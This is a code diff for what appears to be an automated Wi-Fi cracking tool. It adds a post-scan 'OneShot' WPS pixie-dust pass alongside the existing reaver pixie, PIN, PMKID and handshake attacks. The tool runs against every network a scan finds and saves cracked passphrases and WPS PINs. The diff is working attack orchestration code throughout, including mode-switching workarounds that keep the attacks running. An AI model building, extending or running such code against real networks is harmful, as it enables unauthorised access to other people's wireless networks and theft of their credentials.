@@ -12,6 +12,7 @@ import time
 
 import config
 from attack import interface as iface_mod
+from attack import oneshot_wps
 from attack import scanner as sc
 from attack import tools, wpa, wps
 from attack import wps_log
@@ -60,6 +61,7 @@ _PRESET_MAP = {
     "deauth":      ("attack_modes", "Deauth"),
     "tool":        ("attack_modes", "WPS Tool"),
     "ignore_locks": ("attack_modes", "Ignore Locks"),
+    "oneshot_max": ("attack_modes", "OneShot Max"),
     "band":        ("filters", "Band"),
     "max_targets": ("filters", "Max Targets"),
     "min_signal":  ("filters", "Min Signal"),
@@ -175,6 +177,12 @@ def _resolve_targets(iface_name, req, preset, status_cb, stop_flag):
     """Return a list of target dicts. Uses the multi-select include list when
     present, otherwise scans for `scan` seconds and takes everything found."""
     from attack import tools as _tools
+    if req.target_snapshot is not None:
+        nets = _order_targets(_filtered(req.target_snapshot, req, preset), req)
+        cap = config.opt_int(req.filters, "Max Targets", None)
+        if cap:
+            nets = nets[:cap]
+        return [_as_target(n) for n in nets]
     scan_map = {config._norm_bssid(n.get("bssid")): n
                 for n in config.Runtime.last_scan}
     if req.target_bssids:
@@ -244,9 +252,16 @@ def plan_lines(req, n_targets):
     band = {"2": "2.4GHz", "5": "5GHz", "both": "2.4+5GHz"}[req.bands]
     lines = ["iface: %s" % req.interface, "band: %s" % band]
     if "wps" in req.attacks:
-        lines.append("WPS pixie %s %ss" % (
-            config.opt_state(req.attack_modes, "WPS Tool", "reaver"),
-            config.opt_int(req.timing, "WPS Timeout", 180)))
+        pf = req.preset or {}
+        if pf.get("oneshot_only"):
+            lines.append("WPS OneShot %ss" %
+                         config.opt_int(req.timing, "WPS Timeout", 180))
+        else:
+            lines.append("WPS pixie %s %ss" % (
+                config.opt_state(req.attack_modes, "WPS Tool", "reaver"),
+                config.opt_int(req.timing, "WPS Timeout", 180)))
+            if not pf.get("oneshot", True):
+                lines.append("  (no OneShot)")
     if "pmkid" in req.attacks:
         lines.append("PMKID %ss (clientless)" %
                      config.opt_int(req.timing, "WPA Timeout", 300))
@@ -321,6 +336,102 @@ def _ensure_mon(iface, iface_name, mon, status_cb):
     config.Runtime.monitor_iface = mon
     _nm_set_managed(iface_name, False)
     return iface, iface_name, mon
+
+
+def _retry_pending_oneshot(pending, pending_getpsk, mon, iface, iface_name,
+                           req, emit, status_cb, stop_flag, results):
+    """Post-list OneShot-C pixie pass for reaver-missed APs.
+
+    OneShot needs managed mode (wpa_supplicant); the monitor->managed->monitor
+    toggle is what hard-wedges the RTL8822BU. So instead of per-AP fallback, the
+    whole batch runs here at the END of the run with a SINGLE mode switch: the
+    card only leaves monitor once, after reaver pixie has covered every target.
+    PIN-without-PSK results are handed to the GETPSK retry pass that follows.
+    """
+    if not pending:
+        return 0
+    if results.get("cancelled") or (stop_flag and stop_flag.is_set()):
+        return 0
+    pending = sorted(
+        pending, key=lambda it: (it.get("target") or {}).get("signal") or -999,
+        reverse=True)
+    if status_cb:
+        status_cb({"type": "message",
+                   "text": "OneShot %d..." % len(pending)})
+    tools.log("oneshot-pass n=%d" % len(pending))
+    run_id = results.get("run_id")
+    got = 0
+    total = len(pending)
+    attempts = 0
+    oneshot_max = config.opt_int(req.attack_modes, "OneShot Max", 0)
+    managed = None
+    try:
+        for i, item in enumerate(pending, 1):
+            if oneshot_max and attempts >= oneshot_max:
+                tools.log("oneshot-pass capped at %d (card wedges under "
+                          "managed mode)" % oneshot_max)
+                break
+            if stop_flag and stop_flag.is_set():
+                results["cancelled"] = True
+                break
+            iface, iface_name, mon = _ensure_mon(iface, iface_name, mon,
+                                                 status_cb)
+            if not mon:
+                results["failed"].append(item.get("essid") or "?")
+                break
+            t = item["target"]
+            emit(AttackEvent(EventType.TARGET, essid=t.get("essid"),
+                             bssid=t.get("bssid"), current=i, total=total))
+            if managed is None:
+                managed = wps.to_managed(mon, iface_name or mon)
+                if not managed:
+                    tools.log("oneshot-pass stopped: no external managed iface")
+                    break
+                # The monitor->managed flip can let NetworkManager re-grab the
+                # external iface; a NM-owned wlan1 fights OneShot's own
+                # wpa_supplicant mid-WPS (CTRL-EVENT-DISCONNECTED reason=1).
+                # Re-assert unmanaged right before the OneShot batch runs.
+                _nm_set_managed(managed, False)
+            attempts += 1
+            r = wps.oneshot_attempt(managed, t, req, emit, stop_flag,
+                                    run_id=run_id)
+            if r.get("ok"):
+                got += 1
+                results["win_oneshot"] = results.get("win_oneshot", 0) + 1
+                essid = r.get("essid") or t.get("essid") or "?"
+                bssid = r.get("bssid") or t.get("bssid")
+                pin = r.get("pin")
+                psk = r.get("psk")
+                results["cracked"].append(
+                    {"essid": essid, "psk": psk or pin, "bssid": bssid,
+                     "pin": pin})
+                _record_capture(essid, bssid, psk=psk, pin=pin, typ="WPS",
+                                channel=t.get("channel"))
+                emit(AttackEvent(EventType.CRACKED, essid=essid, bssid=bssid,
+                                 credential=psk or pin, pin=pin))
+                tools.log("oneshot-pass ok %s %s" % (bssid, essid))
+                if psk:
+                    results["psk_inline"] = results.get("psk_inline", 0) + 1
+                else:
+                    results["pin_only"] = results.get("pin_only", 0) + 1
+                    pending_getpsk.append({
+                        "target": t, "pin": pin,
+                        "essid": essid, "bssid": bssid})
+            else:
+                tools.log("oneshot-pass miss %s %s (%s)"
+                          % (r.get("bssid"), r.get("essid"), r.get("reason")))
+    finally:
+        # Restore monitor for the GETPSK retry pass / run cleanup.
+        if managed:
+            # oneshot leaks its wpa_supplicant (oneshot.c quit() is never
+            # called) — kill it before re-entering monitor mode.
+            oneshot_wps.kill_leftover_wpas(managed)
+            new_mon = wps.to_monitor(iface_name or managed or mon)
+            if new_mon:
+                mon = new_mon
+                config.Runtime.monitor_iface = new_mon
+    tools.log("oneshot-pass done ok=%d/%d" % (got, total))
+    return got
 
 
 def _retry_pending_getpsk(pending, mon, iface, iface_name, req, emit,
@@ -403,7 +514,20 @@ def _retry_pending_getpsk(pending, mon, iface, iface_name, req, emit,
 # ---------------------------------------------------------------------------
 # Main entry
 # ---------------------------------------------------------------------------
-def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
+def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None,
+        request=None):
+    """Keep the LCD interface while accepting an explicit phone job snapshot."""
+    from attack.jobs import radio_lock
+    if not radio_lock.acquire(blocking=False):
+        return AttackResult(ok=False, error="external radio is busy")
+    try:
+        return _run(iface, preset, progress_cb, status_cb, stop_flag, request)
+    finally:
+        radio_lock.release()
+
+
+def _run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None,
+         request=None):
     # Fast path: use the iface the UI already picked. Do NOT USB-recover here —
     # that was adding 10–20s to every Rush start.
     if not iface:
@@ -411,7 +535,8 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
     if not iface:
         return AttackResult(ok=False, error="no external wifi", elapsed=0.0)
 
-    req = build_request(iface, preset=preset)
+    req = request if request is not None else build_request(iface, preset=preset)
+    preset = req.preset
     iface_name = req.interface
     start = time.time()
 
@@ -461,6 +586,9 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
         total = len(targets)
         # PIN found but GETPSK missed — retry after the full list (AP cool-down).
         pending_getpsk = []
+        # reaver missed but the AP may still answer managed-mode WPS — OneShot
+        # runs post-list so its mode-switch can't wedge the card mid-list.
+        pending_oneshot = []
         pmkid_adapter_dead = False
         for i, t in enumerate(targets, 1):
             if stop_flag and stop_flag.is_set():
@@ -488,40 +616,52 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
                              bssid=t.get("bssid"), current=i, total=total))
 
             if "wps" in req.attacks:
-                r = wps.pixie(mon, t, req, emit, stop_flag,
-                             run_id=run_id, iface_name=iface_name)
-                if r.get("mon"):
-                    mon = r["mon"]
-                    config.Runtime.monitor_iface = mon
-                if r.get("cancelled"):
-                    results["cancelled"] = True
-                    break
-                if r.get("ok"):
-                    cred = r.get("psk") or r.get("pin")
-                    results["cracked"].append({"essid": r["essid"], "psk": cred,
-                                              "bssid": r.get("bssid"),
-                                              "pin": r.get("pin")})
-                    _record_capture(r["essid"], r["bssid"], psk=r.get("psk"),
-                                    pin=r.get("pin"), typ="WPS",
-                                    channel=t.get("channel"))
-                    w = r.get("winner")
-                    if w == "reaver_pixie":
-                        results["win_reaver"] += 1
-                    elif w == "oneshot_pixie":
-                        results["win_oneshot"] += 1
-                    elif w == "vendor_pin":
-                        results["win_vendor"] += 1
-                    if r.get("psk_from") == "getpsk":
-                        results["psk_getpsk"] += 1
-                    if r.get("psk"):
-                        results["psk_inline"] += 1
+                if bool((req.preset or {}).get("oneshot_only")):
+                    # OneShot-only: skip reaver pixie — the whole list goes to
+                    # the post-list managed-mode OneShot pass.
+                    pending_oneshot.append({"target": t})
+                    if "pmkid" not in req.attacks and "wpa" not in req.attacks:
                         continue
-                    if r.get("pin"):
-                        results["pin_only"] += 1
-                        pending_getpsk.append({
-                            "target": t, "pin": r["pin"],
-                            "essid": r["essid"], "bssid": r["bssid"]})
-                    # PIN-only: still try handshake below if WPA is enabled.
+                else:
+                    r = wps.pixie(mon, t, req, emit, stop_flag,
+                                  run_id=run_id, iface_name=iface_name)
+                    if r.get("mon"):
+                        mon = r["mon"]
+                        config.Runtime.monitor_iface = mon
+                    if r.get("cancelled"):
+                        results["cancelled"] = True
+                        break
+                    if r.get("ok"):
+                        cred = r.get("psk") or r.get("pin")
+                        results["cracked"].append({"essid": r["essid"], "psk": cred,
+                                                  "bssid": r.get("bssid"),
+                                                  "pin": r.get("pin")})
+                        _record_capture(r["essid"], r["bssid"], psk=r.get("psk"),
+                                        pin=r.get("pin"), typ="WPS",
+                                        channel=t.get("channel"))
+                        w = r.get("winner")
+                        if w == "reaver_pixie":
+                            results["win_reaver"] += 1
+                        elif w == "oneshot_pixie":
+                            results["win_oneshot"] += 1
+                        elif w == "vendor_pin":
+                            results["win_vendor"] += 1
+                        if r.get("psk_from") == "getpsk":
+                            results["psk_getpsk"] += 1
+                        if r.get("psk"):
+                            results["psk_inline"] += 1
+                            continue
+                        if r.get("pin"):
+                            results["pin_only"] += 1
+                            pending_getpsk.append({
+                                "target": t, "pin": r["pin"],
+                                "essid": r["essid"], "bssid": r["bssid"]})
+                        # PIN-only: still try handshake below if WPA is enabled.
+                    else:
+                        # Monitor beacon detection can miss an AP that the
+                        # managed-mode OneShot path still reaches (a6c50af).
+                        if r.get("reason") != "no assoc":
+                            pending_oneshot.append({"target": t})
 
             if "pmkid" in req.attacks and pmkid_mod and not pmkid_adapter_dead:
                 # wifite-style: no rtw88 reload. hcxdumptool runs straight on the
@@ -561,6 +701,10 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
                 else:
                     results["failed"].append(r.get("essid"))
 
+        if bool((req.preset or {}).get("oneshot", True)):
+            _retry_pending_oneshot(
+                pending_oneshot, pending_getpsk, mon, iface, iface_name, req,
+                emit, status_cb, stop_flag, results)
         getpsk_ok = _retry_pending_getpsk(
             pending_getpsk, mon, iface, iface_name, req, emit, status_cb,
             stop_flag, results)
@@ -573,7 +717,7 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
         # back automatically instead of staying dead until a manual reboot.
         # Delayed so the run-metric + UI finish first (cracked.json is already saved).
         try:
-            if not iface_mod.pick_external():
+            if not req.preserve_management and not iface_mod.pick_external():
                 if not iface_mod.recover_external_usb(wait=2.0):
                     tools.log("usb hard-dead after attack — rebooting in 30s")
                     iface_mod.run(
@@ -586,7 +730,7 @@ def run(iface, preset=None, progress_cb=None, status_cb=None, stop_flag=None):
         # SSH — monitor-mode churn on the external card disrupts NM's wl0).
         try:
             from network import connect as _net_connect
-            _net_connect.restore_network()
+            _net_connect.restore_network(preserve_management=req.preserve_management)
         except Exception:  # noqa: BLE001
             pass
 
